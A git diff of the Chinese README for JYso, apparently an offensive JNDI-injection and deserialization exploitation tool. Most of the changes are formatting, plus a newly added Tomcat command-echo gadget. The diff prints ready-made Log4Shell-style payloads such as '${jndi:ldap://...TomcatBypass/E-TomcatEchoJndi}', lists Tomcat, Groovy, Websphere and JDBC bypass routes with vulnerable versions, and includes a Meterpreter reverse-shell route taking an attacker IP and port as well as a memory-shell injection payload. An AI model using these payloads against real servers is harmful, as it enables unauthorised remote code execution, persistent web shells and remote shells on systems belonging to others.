@@ -10,17 +10,17 @@
     - 9.0.63后forceString选项已作为安全强化措施删除
     - tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 2.6.7）可用
 - GroovyBypass路由
-  - 通过 groovy.lang.GroovyShell 来构造命令执行
+    - 通过 groovy.lang.GroovyShell 来构造命令执行
 - WebsphereBypass路由
-  - 通过 com.ibm.ws.client.applicationclient.ClientJ2CCFFactory 构造类加载
+    - 通过 com.ibm.ws.client.applicationclient.ClientJ2CCFFactory 构造类加载
 - TomcatJdbc路由
-  - 可选factoryType
-    - org.apache.tomcat.dbcp.dbcp2.BasicDataSourceFactory
-    - org.apache.tomcat.dbcp.dbcp.BasicDataSourceFactory
-    - org.apache.commons.dbcp2.BasicDataSourceFactory
-    - org.apache.commons.dbcp.BasicDataSourceFactory
-    - com.alibaba.druid.pool.DruidDataSourceFactory
-    - org.apache.tomcat.jdbc.pool.DataSourceFactory
+    - 可选factoryType
+        - org.apache.tomcat.dbcp.dbcp2.BasicDataSourceFactory
+        - org.apache.tomcat.dbcp.dbcp.BasicDataSourceFactory
+        - org.apache.commons.dbcp2.BasicDataSourceFactory
+        - org.apache.commons.dbcp.BasicDataSourceFactory
+        - com.alibaba.druid.pool.DruidDataSourceFactory
+        - org.apache.tomcat.jdbc.pool.DataSourceFactory
 
 
 使用 ```java -jar JYso-[version].jar -j -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
@@ -155,6 +155,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 - 命令 `EX-AllEcho`：DFS 找 Request 命令执行回显
 - 命令 `EX-TomcatEcho`：Tomcat 命令执行回显
+  - E-TomcatEchoJndi：JNDI 模式下 Tomcat 命令执行回显
 - 命令 `EX-SpringEcho`：Spring 命令执行回显
 - 命令 `EX-JbossEcho`：Jboss 命令执行回显
 - 命令 `EX-jettyEcho`：Jetty 命令执行回显
@@ -173,7 +174,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 + JNDI-Injection-Exploit 用法：
 + 不需要参数时
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-TomcatEcho}
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-TomcatEchoJndi}
 ```
 + 需要参数时
 ```
@@ -230,7 +231,7 @@ ldap://127.0.0.1:1389/TomcatBypass/E-Meterpreter/msf/[msf_ip]/[msf_port]
 ldap://127.0.0.1:1389/[Controller]/[M-EX-MS-MemShellClass-...]/shell/base64params
 ```
 
-对于 TomcatJdbc 路由: 
+对于 TomcatJdbc 路由:
 ```
 jndi:ldap://127.0.0.1:1389/TomcatJdbc/M-EX-MS-TSMSFromJMXS/org.apache.tomcat.jdbc.pool.DataSourceFactory/shell/LXB3IDEyMzQ1Ng==
 ```
